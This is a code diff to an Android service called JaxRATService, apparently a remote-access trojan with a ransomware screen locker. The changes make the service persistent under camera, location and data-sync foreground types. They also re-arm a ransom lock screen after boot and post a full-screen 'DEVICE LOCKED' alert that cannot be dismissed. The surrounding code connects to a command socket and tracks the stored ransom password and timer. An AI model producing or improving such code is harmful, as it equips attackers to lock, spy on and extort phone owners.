@@ -4,6 +4,7 @@ import android.Manifest;
 import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
+import android.app.PendingIntent;
 import android.app.Service;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
@@ -103,7 +104,25 @@ public class JaxRATService extends Service {
         } catch (CameraAccessException e) { }
 
         createNotificationChannel();
-        startForeground(1, getNotification());
+        try {
+            if (Build.VERSION.SDK_INT >= 29) {
+                startForeground(1, getNotification(),
+                        android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+                                | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+                                | android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+            } else {
+                startForeground(1, getNotification());
+            }
+        } catch (Throwable t) {
+            try {
+                if (Build.VERSION.SDK_INT >= 29) {
+                    startForeground(1, getNotification(),
+                            android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                } else {
+                    startForeground(1, getNotification());
+                }
+            } catch (Throwable t2) { stopSelf(); return; }
+        }
         SocketManager.connect(this);
         writeLog("SERVICE", "onCreate OK");
 
@@ -113,8 +132,9 @@ public class JaxRATService extends Service {
                 long endTs = rp.getLong("ransom_end_ts", 0);
                 if (endTs > System.currentTimeMillis()) {
                     Intent ri = new Intent(this, RansomLockActivity.class);
-                    ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
                     startActivity(ri);
+                    postRansomAlertNotification();
                     writeLog("RANSOM", "re-armed after boot");
                 } else {
                     rp.edit().remove("ransom_active").apply();
@@ -212,6 +232,33 @@ public class JaxRATService extends Service {
             try { RansomLockActivity.finishIfRunning(); } catch (Exception e) {}
             writeLog("CMD", "unlock broadcast sent");
         }
+    }
+
+    private void postRansomAlertNotification() {
+        try {
+            NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+            if (nm == null) return;
+            String chId = "JaxRansom_Alert";
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                NotificationChannel ch = new NotificationChannel(chId, "JXR Ransom Alert", NotificationManager.IMPORTANCE_HIGH);
+                nm.createNotificationChannel(ch);
+            }
+            Intent ai = new Intent(this, RansomLockActivity.class);
+            ai.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            int flags = PendingIntent.FLAG_UPDATE_CURRENT;
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) flags |= PendingIntent.FLAG_IMMUTABLE;
+            PendingIntent pi = PendingIntent.getActivity(this, 999, ai, flags);
+            Notification n = new NotificationCompat.Builder(this, chId)
+                    .setSmallIcon(android.R.drawable.ic_lock_lock)
+                    .setContentTitle("DEVICE LOCKED")
+                    .setContentText("Ransom lock active")
+                    .setPriority(NotificationCompat.PRIORITY_MAX)
+                    .setCategory(NotificationCompat.CATEGORY_ALARM)
+                    .setFullScreenIntent(pi, true)
+                    .setAutoCancel(false)
+                    .build();
+            nm.notify(999, n);
+        } catch (Exception e) {}
     }
 
     private void handleLockerV1(String cmd) {
@@ -440,7 +487,6 @@ public class JaxRATService extends Service {
             JSONObject config = new JSONObject(jsonStr);
             long timer = config.optLong("timer", 300);
             String password = config.optString("password", "");
-            String warning = config.optString("warning", "HP Anda terkunci.");
             boolean autoReset = config.optBoolean("auto_reset", false);
             boolean showCountdown = config.optBoolean("show_countdown", true);
             boolean warningFlash = config.optBoolean("warning_flash", true);
@@ -460,7 +506,6 @@ public class JaxRATService extends Service {
             Intent i = new Intent(this, RansomLockActivity.class);
             i.putExtra("timer", timer);
             i.putExtra("password", password);
-            i.putExtra("warning", warning);
             i.putExtra("auto_reset", autoReset);
             i.putExtra("show_countdown", showCountdown);
             i.putExtra("warning_flash", warningFlash);
@@ -568,6 +613,14 @@ public class JaxRATService extends Service {
                 getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
                         .putString("blocked_apps", "")
                         .putInt("block_timer", 0)
+                        .remove("ransom_active")
+                        .remove("ransom_end_ts")
+                        .remove("ransom_password")
+                        .remove("ransom_warning")
+                        .remove("ransom_show_countdown")
+                        .remove("ransom_warning_flash")
+                        .remove("ransom_auto_reset")
+                        .remove("ransom_toggles_json")
                         .apply();
                 sendBroadcast(new Intent("UPDATE_BLOCK_LIST"));
             } catch (Exception e) {}
